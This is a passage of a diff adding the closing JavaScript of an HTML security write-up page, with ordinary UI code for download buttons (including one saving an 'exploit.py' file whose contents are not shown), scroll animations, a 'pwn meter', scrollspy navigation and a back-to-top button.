+  var a = doc.createElement('a');
+  a.href = url; a.download = name;
+  body.appendChild(a); a.click(); body.removeChild(a);
+  window.setTimeout(function(){ URL.revokeObjectURL(url); }, 2000);
+}
+var dlBtn = doc.getElementById('dlExploit');
+if (dlBtn) dlBtn.addEventListener('click', function(){
+  var code = doc.getElementById('exploitCode');
+  download('exploit.py', code.innerText, 'text/x-python');
+  flash(dlBtn, true, 'SAVED \u2713');
+});
+var saveBtn = doc.getElementById('saveBtn');
+if (saveBtn) saveBtn.addEventListener('click', function(){
+  var html = '<!DOCTYPE html>\n' + doc.documentElement.outerHTML;
+  download('cohort-writeup.html', html, 'text/html');
+  flash(saveBtn, true, 'SAVED \u2713');
+});
+
+/* ---------- reveals ---------- */
+var rvEls = doc.querySelectorAll('.rv');
+if ('IntersectionObserver' in window && !reduced){
+  var ro = new IntersectionObserver(function(entries){
+    entries.forEach(function(en){
+      if (en.isIntersecting){ en.target.classList.add('in'); ro.unobserve(en.target); }
+    });
+  }, { threshold: 0.1, rootMargin: '0px 0px -6% 0px' });
+  for (var r = 0; r < rvEls.length; r++) ro.observe(rvEls[r]);
+} else {
+  for (var r2 = 0; r2 < rvEls.length; r2++) rvEls[r2].classList.add('in');
+}
+
+/* ---------- pwn meter ---------- */
+var fill = doc.getElementById('meterFill'), pct = doc.getElementById('meterPct');
+if (fill && pct){
+  if (!reduced && 'IntersectionObserver' in window){
+    fill.style.width = '0%'; pct.textContent = '0%';
+    var mo = new IntersectionObserver(function(entries){
+      entries.forEach(function(en){
+        if (!en.isIntersecting) return;
+        mo.disconnect();
+        fill.style.width = '100%';
+        var t0 = 0;
+        var count = function(ts){
+          if (!t0) t0 = ts;
+          var k = Math.min(1, (ts - t0) / 2200);
+          var eased = 1 - Math.pow(1 - k, 3);
+          pct.textContent = Math.round(eased * 100) + '%';
+          if (k < 1) window.requestAnimationFrame(count);
+        };
+        window.requestAnimationFrame(count);
+      });
+    }, { threshold: 0.4 });
+    mo.observe(fill.parentElement);
+  } else {
+    fill.style.width = '100%'; pct.textContent = '100%';
+  }
+}
+
+/* ---------- scrollspy ---------- */
+var spyLinks = doc.querySelectorAll('[data-spy]');
+var sectionIds = [];
+for (var s = 0; s < spyLinks.length; s++){
+  var id = spyLinks[s].getAttribute('data-spy');
+  if (sectionIds.indexOf(id) === -1) sectionIds.push(id);
+}
+function setActive(id){
+  for (var i = 0; i < spyLinks.length; i++){
+    var on = spyLinks[i].getAttribute('data-spy') === id;
+    spyLinks[i].classList.toggle('active', on);
+    if (on) spyLinks[i].setAttribute('aria-current','true');
+    else spyLinks[i].removeAttribute('aria-current');
+  }
+}
+if ('IntersectionObserver' in window){
+  var so = new IntersectionObserver(function(entries){
+    entries.forEach(function(en){
+      if (en.isIntersecting) setActive(en.target.id);
+    });
+  }, { rootMargin: '-40% 0px -55% 0px', threshold: 0 });
+  sectionIds.forEach(function(id){
+    var el = doc.getElementById(id);
+    if (el) so.observe(el);
+  });
+}
+
+/* ---------- progress + toTop ---------- */
+var prog = doc.getElementById('progress'), toTop = doc.getElementById('toTop');
+var ticking = false;
+function onScroll(){
+  if (ticking) return;
+  ticking = true;
+  window.requestAnimationFrame(function(){
+    var y = window.scrollY || doc.documentElement.scrollTop;
+    var max = doc.documentElement.scrollHeight - window.innerHeight;
+    var p = max > 0 ? (y / max) * 100 : 0;
+    if (prog) prog.style.width = p + '%';
+    if (toTop) toTop.classList.toggle('show', y > 600);
+    ticking = false;
+  });
+}
+window.addEventListener('scroll', onScroll, { passive:true });
+onScroll();
+if (toTop) toTop.addEventListener('click', function(){
+  window.scrollTo({ top:0, behavior: reduced ? 'auto' : 'smooth' });
+});
+})();
+</script>
+</body>
+</html>
